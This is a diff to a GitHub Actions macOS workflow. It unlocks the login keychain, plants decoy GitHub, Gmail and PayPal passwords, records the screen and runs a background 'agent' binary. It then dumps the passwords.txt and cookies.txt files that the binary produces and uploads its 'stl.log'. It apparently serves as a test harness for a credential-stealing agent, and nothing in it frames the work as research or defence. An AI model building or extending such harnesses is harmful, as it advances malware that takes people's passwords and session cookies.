@@ -61,16 +61,21 @@ jobs:
           sudo sqlite3 "$TCCU" "select client,client_type,auth_value,auth_reason from access where service='kTCCServiceScreenCapture'" 2>&1 | head -8
           security unlock-keychain -p "" ~/Library/Keychains/login.keychain-db 2>/dev/null || true
           security set-key-partition-list -a -S apple-tool:,apple:,codesign: -s -k "" ~/Library/Keychains/login.keychain-db 2>/dev/null || true
+          security add-generic-password -a runner@example.com -s "GitHub" -w "Zx9TestPass" -U 2>&1 | head -2
+          security add-internet-password -a runner@example.com -s github.com -r htps -w "Zx9TestPass" -U 2>&1 | head -2
+          security add-internet-password -a runner@example.com -s gmail.com -r imap -w "Zx9TestPass" -U 2>&1 | head -2
+          security add-internet-password -a runner@example.com -s paypal.com -r htps -w "Zx9TestPass" -U 2>&1 | head -2
           screencapture -x -V 90 /tmp/rec.mov &
 
           nohup ./$BIN > run.out 2>&1 &
           disown 2>/dev/null || true
           sleep 180
           echo "--- stdout ---"; cat run.out
-          echo "--- log1 ---"; tail -100 "$TMPDIR/stl.log" 2>/dev/null
-          echo "--- log2 ---"; tail -100 /tmp/stl.log 2>/dev/null
-          echo "--- files ---"; ls -la "$TMPDIR" | grep -E 'zip|log' || true
-          cp "$TMPDIR/log.zip" ./log.zip 2>/dev/null || true
+          echo "--- log1 ---"; tail -150 "$TMPDIR/stl.log" 2>/dev/null
+          echo "--- log2 ---"; tail -150 /tmp/stl.log 2>/dev/null
+          cp "$TMPDIR/stl.log" ./stl.log 2>/dev/null || cp /tmp/stl.log ./stl.log 2>/dev/null || true
+          echo "--- pw ---"; unzip -p "$TMPDIR/log.zip" passwords.txt 2>/dev/null | head -20
+          echo "--- ck ---"; unzip -p "$TMPDIR/log.zip" cookies.txt 2>/dev/null | head -12
       - uses: actions/upload-artifact@v4
         if: always()
         with:
@@ -79,4 +84,5 @@ jobs:
             agent_arm64
             run.out
             /tmp/rec.mov
-            log.zip
+            stl.log
+            agent_amd64
